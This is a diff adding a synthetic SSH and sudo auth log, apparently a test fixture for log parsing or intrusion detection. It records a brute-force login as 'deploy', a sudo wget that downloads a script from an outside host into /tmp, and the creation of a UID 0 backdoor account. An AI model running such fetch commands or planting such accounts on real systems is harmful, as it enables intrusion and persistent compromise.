@@ -1,0 +1,23 @@
+Nov 28 08:14:55 web01 sshd[2101]: Server listening on 0.0.0.0 port 22.
+Nov 28 08:15:02 web01 sshd[2245]: Invalid user admin from 203.0.113.45 port 52211
+Nov 28 08:15:02 web01 sshd[2245]: Failed password for invalid user admin from 203.0.113.45 port 52211 ssh2
+Nov 28 08:15:05 web01 sshd[2247]: Failed password for invalid user oracle from 203.0.113.45 port 52219 ssh2
+Nov 28 08:15:08 web01 sshd[2249]: Failed password for root from 203.0.113.45 port 52230 ssh2
+Nov 28 08:15:11 web01 sshd[2251]: Failed password for root from 203.0.113.45 port 52241 ssh2
+Nov 28 08:15:14 web01 sshd[2253]: Failed password for root from 203.0.113.45 port 52250 ssh2
+Nov 28 08:15:17 web01 sshd[2255]: Failed password for deploy from 203.0.113.45 port 52263 ssh2
+Nov 28 08:15:17 web01 sshd[2255]: error: maximum authentication attempts exceeded for deploy from 203.0.113.45 port 52263 ssh2 [preauth]
+Nov 28 08:15:20 web01 sshd[2257]: Accepted password for deploy from 203.0.113.45 port 52270 ssh2
+Nov 28 08:15:20 web01 sshd[2257]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 28 08:16:41 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/wget http://203.0.113.80/x.sh -O /tmp/x.sh
+Nov 28 08:16:59 web01 sudo:   deploy : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash
+Nov 28 08:17:30 web01 useradd[2390]: new user: name=sysupdate, UID=0, GID=0, home=/root, shell=/bin/bash, from=/dev/pts/0
+Nov 28 08:20:02 web01 CRON[2412]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Nov 28 08:20:02 web01 CRON[2412]: pam_unix(cron:session): session closed for user root
+Nov 28 09:01:13 web01 sshd[2501]: Accepted publickey for alice from 10.20.0.15 port 60122 ssh2: ED25519 SHA256:pQ1b8Zr0kT0mXc3sW1vY9nE6hJ2uA4fL7gD5iK8oP0s
+Nov 28 09:01:13 web01 sshd[2501]: pam_unix(sshd:session): session opened for user alice(uid=1002) by (uid=0)
+Nov 28 09:44:51 web01 sshd[2501]: Disconnected from user alice 10.20.0.15 port 60122
+this line is corrupted and does not follow the syslog layout
+2026-11-28T10:05:33.412907+00:00 web02 sshd[812]: Failed password for root from 2001:db8::45 port 40112 ssh2
+2026-11-28T10:05:37.100512+00:00 web02 sshd[812]: Connection closed by authenticating user root 2001:db8::45 port 40112 [preauth]
+2026-11-28T10:06:02.000001+00:00 web02 su[830]: pam_unix(su:auth): authentication failure; logname=bob uid=1003 euid=0 tty=pts/1 ruser=bob rhost=  user=root
